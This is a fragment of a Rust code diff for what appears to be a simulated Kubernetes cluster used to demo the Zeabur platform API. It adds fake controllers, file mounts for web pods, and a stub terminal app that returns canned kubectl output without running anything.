+        let Some(container) = spec.containers.iter_mut().find(|c| c.name == "web") else {
+            continue;
+        };
+        if container.volume_mounts == web.volume_mounts {
+            continue;
+        }
+        container.volume_mounts.clone_from(&web.volume_mounts);
+        spec.volumes.clone_from(&template.volumes);
+        let key = format!("shop/{name}");
+        let Some(mut files) = pod_files().remove(&key) else {
+            continue;
+        };
+        for mount in web
+            .volume_mounts
+            .iter()
+            .flatten()
+            .filter(|m| m.sub_path.as_deref() == Some("file"))
+        {
+            let text = shop
+                .config_maps
+                .iter()
+                .find(|c| c.metadata.name.as_ref() == Some(&mount.name))
+                .and_then(|c| c.data.as_ref()?.get("file"));
+            files.file(&mount.mount_path, text.map_or("hidden", String::as_str));
+        }
+        state.files.insert(key, files);
+    }
+}
+
 fn kubelet(cluster: MemoryCluster) {
     controller(cluster, 700, |s| {
+        mount_web_files(s);
         let now = clock().to_string();
         for objects in s.objects.values_mut() {
             for pod in &mut objects.pods {
@@ -4789,7 +5122,6 @@ fn kubelet(cluster: MemoryCluster) {
 fn start(pod: &mut Pod, now: &str) {
     let labels = pod.metadata.labels.as_ref();
     let tools = labels.is_some_and(|l| l.contains_key("zeabur.com/tools"));
-    let shell = labels.is_some_and(|l| l.contains_key(zeabur_plan::node_shell::LABEL));
     let added: Vec<String> = pod
         .spec
         .as_ref()
@@ -4821,17 +5153,12 @@ fn start(pod: &mut Pod, now: &str) {
         }
     }
     let phase = status_map.get("phase").and_then(Value::as_str);
-    if (tools && phase != Some("Running")) || (shell && phase.is_none()) {
-        let container = if tools {
-            "tools"
-        } else {
-            zeabur_plan::node_shell::CONTAINER
-        };
+    if tools && phase != Some("Running") {
         status_map.insert("phase".to_owned(), json!("Running"));
         status_map.insert("startTime".to_owned(), json!(now));
         status_map.insert(
             "containerStatuses".to_owned(),
-            json!([{"name": container, "image": container, "imageID": "", "ready": true,
+            json!([{"name": "tools", "image": "tools", "imageID": "", "ready": true,
                 "restartCount": 0, "state": running}]),
         );
         changed = true;
@@ -5142,6 +5469,7 @@ async fn main() -> std::io::Result<()> {
     object_storage_keys(&mut state);
     autoscalers(&mut state);
     scans(&mut state);
+    alerts(&mut state);
     scaling(&mut state);
     uptime(&mut state);
     docs_build_pod(&mut state);
@@ -5233,6 +5561,18 @@ async fn main() -> std::io::Result<()> {
             ..zeabur_api::settings::GitHubSettings::default()
         },
     };
+    controller(cluster.clone(), 500, |s| {
+        for db in &mut s.dynamic {
+            if db
+                .types
+                .as_ref()
+                .is_some_and(|t| t.kind == "PerconaServerMongoDB")
+            {
+                let generation = db.metadata.generation.unwrap_or(1);
+                set_status(db, "observedGeneration", json!(generation));
+            }
+        }
+    });
     kubelet(cluster.clone());
     upload_controller(cluster.clone(), fake_registry().await?);
     if !matches!(velero_mode().as_str(), "none" | "location") {
@@ -5271,9 +5611,11 @@ async fn main() -> std::io::Result<()> {
         clock,
         resolver: Arc::new(dns()),
         images: Some(Arc::new(images)),
+        sites: Some(Arc::new(FakeSites)),
         terminals,
         catalog: Some(Arc::new(zeabur_api::cluster::catalog::Fixture::default())),
         s3_endpoint: Some(fake_s3().await?),
+        own_terminal: own_terminal(),
         ..zeabur_api::Options::default()
     };
     let app = zeabur_api::router_with(Arc::new(access), options).fallback_service(
@@ -5289,6 +5631,33 @@ async fn main() -> std::io::Result<()> {
     let listener = tokio::net::TcpListener::bind(addr).await?;
     println!("listening on http://{}", listener.local_addr()?);
     axum::serve(listener, app).await
+}
+
+/// The person's own terminal, when `ZEABUR_DEMO_OWN_TERMINAL` is set: `app` plays a terminal app,
+/// anything else has none.
+fn own_terminal() -> Option<OwnTerminal> {
+    let app = (std::env::var("ZEABUR_DEMO_OWN_TERMINAL").ok()? == "app")
+        .then(|| -> Arc<dyn App> { Arc::new(FakeApp) });
+    let kubectl = Kubectl {
+        kubeconfig: None,
+        context: Some("demo".to_owned()),
+        server: None,
+    };
+    Some(OwnTerminal { kubectl, app })
+}
+
+/// Runs nothing and says that it did.
+struct FakeApp;
+
+impl App for FakeApp {
+    fn kubectl(&self, _args: Vec<String>) -> Output<'_> {
+        let said = "Creating debugging pod node-debugger-demo with container debugger on node.";
+        Box::pin(std::future::ready(Ok(said.to_owned())))
+    }
+
+    fn open(&self, _args: Vec<String>, _beside: Option<Vec<String>>) -> Output<'_, Option<String>> {
+        Box::pin(std::future::ready(Ok(None)))
+    }
 }
 
 /// The keys of lab's `files` store, which Zeabur reads to reach the gateway [`fake_s3`] plays.
